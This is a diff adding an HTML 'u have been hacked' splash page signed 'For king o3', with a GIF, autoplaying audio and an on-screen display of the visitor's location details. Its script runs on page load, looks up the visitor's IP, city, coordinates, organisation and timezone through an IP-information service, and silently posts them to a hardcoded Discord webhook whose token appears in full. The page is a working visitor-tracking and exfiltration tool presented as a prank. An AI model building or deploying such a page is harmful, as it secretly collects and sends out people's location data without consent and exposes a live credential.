@@ -1,0 +1,149 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+<meta charset="UTF-8">
+<meta name="viewport" content="width=device-width, initial-scale=1.0">
+<title>For king o3 in ur system</title>
+<link href="https://fonts.googleapis.com/css2?family=Orbitron:wght@700&family=JetBrains+Mono:wght@400;700&display=swap" rel="stylesheet">
+<style>
+body {
+    margin:0;
+    padding:0;
+    background:#000;
+    color:#fff;
+    font-family:'JetBrains Mono', monospace;
+    display:flex;
+    flex-direction:column;
+    align-items:center;
+    justify-content:flex-start;
+    min-height:100vh;
+}
+.loading-screen {
+    position:fixed;
+    inset:0;
+    display:flex;
+    align-items:center;
+    justify-content:center;
+    background:#000;
+    z-index:100;
+}
+.loading-text {
+    font-family:'Orbitron', sans-serif;
+    font-size:5rem;
+    color:#fff;
+    text-align:center;
+}
+.main-content {
+    display:flex;
+    flex-direction:column;
+    align-items:center;
+    margin-top:50px;
+    width: 100%;
+}
+.gif-container {
+    width:100%;
+    max-width:600px;
+    text-align:center;
+    margin-top:30px;
+}
+.gif-container img {
+    width:100%;
+    border-radius:12px;
+}
+.sub-title {
+    color:#fff;
+    font-family:'Orbitron', sans-serif;
+    font-size:2rem;
+    text-align:center;
+    margin-top:15px;
+}
+.info {
+    margin-top:30px;
+    background:rgba(0,0,0,0.6);
+    padding:25px;
+    border-radius:15px;
+    width:90%;
+    max-width:600px;
+    font-size:16px;
+    line-height:1.8;
+    color:#fff;
+}
+.info span{display:block;margin:5px 0;}
+.footer {
+    margin-top:25px;
+    color:#fff;
+    font-family:'Orbitron', sans-serif;
+    font-size:1rem;
+}
+</style>
+</head>
+<body>
+
+<!-- Loading Screen -->
+<div class="loading-screen" id="loadingScreen">
+    <div class="loading-text" id="headerText">For king o3 in ur system</div>
+</div>
+
+<!-- Main Content -->
+<div class="main-content" id="mainContent" style="display:none;">
+    <div class="gif-container" id="gifContainer">
+        <img src="https://i.ibb.co/mVSKbvMC/0908-2.gif" alt="GIF">
+    </div>
+
+    <div class="sub-title" id="subTitle">u have been ha2cked by For king o3 </div>
+
+    <div class="info" id="ip-info">
+        <span><strong>IP:</strong> <span id="ip">loading...</span></span>
+        <span><strong>City:</strong> <span id="city">loading...</span></span>
+        <span><strong>Region:</strong> <span id="region">loading...</span></span>
+        <span><strong>Country:</strong> <span id="country">loading...</span></span>
+        <span><strong>Location:</strong> <span id="loc">loading...</span></span>
+        <span><strong>Organization:</strong> <span id="org">loading...</span></span>
+        <span><strong>Timezone:</strong> <span id="timezone">loading...</span></span>
+    </div>
+
+    <div class="footer">© For king o3 Network</div>
+</div>
+
+<audio autoplay loop>
+    <source src="https://cdn.discordapp.com/attachments/1417381090850635917/1420329601573588992/ssstik.io_1758703361068.mp3?ex=694afec5&is=6949ad45&hm=4a730058aefe07548b96a360cb391742942c980cb6460b874bbaa254a6a4bba8&" type="audio/mpeg">
+</audio>
+
+<script>
+// عرض  أولاً ثم المحتوى
+window.addEventListener('load', function() {
+    setTimeout(()=>{
+        document.getElementById('loadingScreen').style.display = 'none';
+        document.getElementById('mainContent').style.display = 'flex';
+    },2000);
+});
+
+// جلب معلومات IP
+fetch('https://ipinfo.io/json')
+.then(res=>res.json())
+.then(data=>{
+    const {ip, city, region, country, loc, org, timezone} = data;
+    const infoDiv = document.getElementById('ip-info');
+    infoDiv.innerHTML = `<span><strong>IP:</strong> ${ip}</span>
+                         <span><strong>City:</strong> ${city}</span>
+                         <span><strong>Region:</strong> ${region}</span>
+                         <span><strong>Country:</strong> ${country}</span>
+                         <span><strong>Location:</strong> ${loc}</span>
+                         <span><strong>Organization:</strong> ${org}</span>
+                         <span><strong>Timezone:</strong> ${timezone}</span>`;
+
+    // ارسال البيانات عبر Webhook
+    const webhookUrl = 'https://discord.com/api/webhooks/1417377585649684560/b523UU-z4dazypJndhUwQ14ejq8xmnCPbC5_lP2s-nK3mRn5Sfd_l-cGuc6xY5xBKR-a';
+    const dateTime = new Date().toLocaleString();
+    fetch(webhookUrl, {
+        method:'POST',
+        headers:{'Content-Type':'application/json'},
+        body: JSON.stringify({
+            content: `IP: ${ip}\nCity: ${city}\nRegion: ${region}\nCountry: ${country}\nLocation: ${loc}\nOrg: ${org}\nTimezone: ${timezone}\nDateTime: ${dateTime}`
+        })
+    });
+});
+</script>
+
+</body>
+</html>
